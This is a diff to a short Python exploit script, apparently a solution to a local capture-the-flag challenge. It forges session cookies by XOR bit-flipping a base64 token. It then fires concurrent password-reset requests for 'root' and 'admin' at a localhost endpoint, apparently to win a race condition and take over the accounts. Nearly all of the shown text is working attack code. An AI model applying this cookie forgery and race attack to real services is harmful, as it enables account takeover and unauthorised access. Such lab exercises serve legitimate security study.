@@ -28,9 +28,20 @@ urlsafe_b64encode(c[:4] + bytes([c[4] ^ ord('t') ^ ord('r'), c[5] ^ ord('e') ^ o
 from threading import Thread
 import urllib.request
 import urllib.parse
-cookie = "MJOBaghUFKk="
+
+def read_response(req):
+	urllib.request.urlopen(req).read()
+
+cookie = "dS0KVuWA7Rk="
 data = urllib.parse.urlencode({"username": "root", "current_password": "password", "totp": "123456", "new_password": "new_password"}).encode()
 req = urllib.request.Request("http://localhost:8080/challenge10/reset", data=data, headers={"Content-Type": "application/x-www-form-urlencoded", "Cookie": "session=" + cookie})
-Thread(target=urllib.request.urlopen, args=(req,)).start()
+Thread(target=read_response, args=(req,)).start()
+response = urllib.request.urlopen(req)
+print(response.read())
+
+cookie = "dS0KVvaL7wQd"
+data = urllib.parse.urlencode({"username": "admin", "current_password": "password", "totp": "123456", "new_password": "new_password"}).encode()
+req = urllib.request.Request("http://localhost:8080/challenge10/reset", data=data, headers={"Content-Type": "application/x-www-form-urlencoded", "Cookie": "session=" + cookie})
+Thread(target=read_response, args=(req,)).start()
 response = urllib.request.urlopen(req)
 print(response.read())
